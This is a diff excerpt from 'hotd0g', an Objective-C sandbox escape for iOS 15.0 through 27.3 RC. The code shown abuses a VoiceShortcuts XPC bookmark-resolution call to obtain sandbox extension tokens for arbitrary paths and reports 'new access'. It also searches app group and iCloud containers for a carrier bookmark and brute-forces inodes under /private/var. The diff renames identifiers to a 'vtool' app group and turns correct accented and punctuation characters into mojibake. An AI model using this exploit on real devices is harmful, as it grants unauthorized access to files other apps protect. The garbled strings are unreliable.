@@ -2,12 +2,12 @@
 //  Hotd0gShim.m
 //  hotd0g
 //
-//  Created by Simon Münch on 7/24/26.
+//  Created by Simon MÃ¼nch on 7/24/26.
 //
 
 /*
      hotd0g - A sandbox escape for iOS 15.0 - 27.3 (RC).
-     Copyright (C) 2026 Simon Münch (lostfnm)
+     Copyright (C) 2026 Simon MÃ¼nch (lostfnm)
 
      This program is free software: you can redistribute it and/or modify
      it under the terms of the GNU General Public License as published by
@@ -40,7 +40,7 @@ extern int sandbox_extension_release(int64_t handle);
 @class FPSandboxingURLWrapper;
 
 /// resolveBookmarkData: replies with THREE args (wrapper, bookmark, error). Matching the
-/// exact signature matters — a bare (id) reply yields a misleading 4097/INTERRUPTED error.
+/// exact signature matters â€” a bare (id) reply yields a misleading 4097/INTERRUPTED error.
 @protocol HDVoiceShortcuts <NSObject>
 - (void)getVoiceShortcutsWithCompletion:(void (^)(NSArray *shortcuts, NSError *error))completion;
 - (void)resolveBookmarkData:(NSData *)data
@@ -392,7 +392,7 @@ NSDictionary *hd_grant(NSString *path) {
         L(@"  cannot lstat (errno=%@) -> UNTESTED, bookmark cannot be built", before[@"errnoValue"]);
         return @{ @"ok": @NO, @"stage": @"lstat", @"tokenClass": @"none",
                   @"tokenBytes": @0, @"handle": @(-1), @"before": before, @"after": before,
-                  @"error": [NSString stringWithFormat:@"lstat failed, errno=%@ — UNTESTED, not denied",
+                  @"error": [NSString stringWithFormat:@"lstat failed, errno=%@ â€” UNTESTED, not denied",
                              before[@"errnoValue"]] };
     }
 
@@ -404,7 +404,7 @@ NSDictionary *hd_grant(NSString *path) {
         L(@"  bookmarkDataWithOptions failed: %@ %ld", bmErr.domain, (long)bmErr.code);
         return @{ @"ok": @NO, @"stage": @"bookmark", @"tokenClass": @"none",
                   @"tokenBytes": @0, @"handle": @(-1), @"before": before, @"after": before,
-                  @"error": [NSString stringWithFormat:@"%@ %ld — UNTESTED, not denied",
+                  @"error": [NSString stringWithFormat:@"%@ %ld â€” UNTESTED, not denied",
                              bmErr.domain, (long)bmErr.code] };
     }
     L(@"  bookmark built: %lu B", (unsigned long)bm.length);
@@ -460,7 +460,7 @@ NSDictionary *hd_grant(NSString *path) {
     BOOL gainedRead = (![before[@"listable"] boolValue] && [after[@"listable"] boolValue]) ||
                       (![before[@"readable"] boolValue] && [after[@"readable"] boolValue]);
     L(@"  >>> %@", gainedRead ? @"NEW ACCESS (was denied before the grant)"
-                              : @"already accessible before the grant — not a new win");
+                              : @"already accessible before the grant â€” not a new win");
 
     return @{ @"ok": @(handle > 0 || [after[@"listable"] boolValue] || [after[@"readable"] boolValue]),
               @"stage": @"done",
@@ -892,7 +892,7 @@ static NSString *gCarrierDom = nil;
 static NSString *gCarrierLastError = nil;
 static NSString *gCarrierSource = nil;
 
-static NSString *const kKrCarrierDefaultsKey = @"kratius.hotd0g.fpCarrierBookmark";
+static NSString *const kKrCarrierDefaultsKey = @"vtool.hotd0g.fpCarrierBookmark";
 
 static BOOL ParseCarrierFromBookmark(NSData *bookmark) {
     if (!bookmark.length) return NO;
@@ -992,7 +992,7 @@ static NSArray<NSString *> *CarrierSearchTargets(void) {
     NSString *appDocs = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES) firstObject];
     if (appDocs.length) [targets addObject:appDocs];
     NSURL *groupURL = [[NSFileManager defaultManager]
-        containerURLForSecurityApplicationGroupIdentifier:@"group.com.kratius.hidden"];
+        containerURLForSecurityApplicationGroupIdentifier:@"group.com.vtool.hidden"];
     if (groupURL.path.length) [targets addObject:groupURL.path];
     NSString *mobileDocs = @"/private/var/mobile/Library/Mobile Documents";
     [targets addObject:@"/private/var/mobile/Library/Mobile Documents/com~apple~CloudDocs"];
@@ -1045,7 +1045,7 @@ static BOOL EstablishFPCarrier(BOOL forceRetry) {
     }
 
     gCarrierLastError =
-        @"FileProvider carrier missing. Open Files → On My iPhone → this app’s folder once (no iCloud needed), "
+        @"FileProvider carrier missing. Open Files â†’ On My iPhone â†’ this appâ€™s folder once (no iCloud needed), "
         "then retry Hide. Or enable iCloud Drive, or use a paid cert with Siri entitlement (see blobswap).";
     L(@"carrier FAILED: %@", gCarrierLastError);
     return NO;
@@ -1200,7 +1200,7 @@ static unsigned long long ResolveInodeByWalk(NSString *path) {
         unsigned long long inoMax = KrBootstrapInodeLimit();
         for (NSString *boot in @[@"/private/var/mobile", @"/private/var"]) {
             if (![path hasPrefix:boot]) continue;
-            // /private/var/mobile inode varies by device/OS (27.2–27.3 RC can exceed 512/2048).
+            // /private/var/mobile inode varies by device/OS (27.2â€“27.3 RC can exceed 512/2048).
             for (unsigned long long i = 1; i <= inoMax; i++) {
                 if ([deadline timeIntervalSinceNow] < 0) {
                     L(@"inode bootstrap timed out before fid=%llu (limit %llu)", i, inoMax);
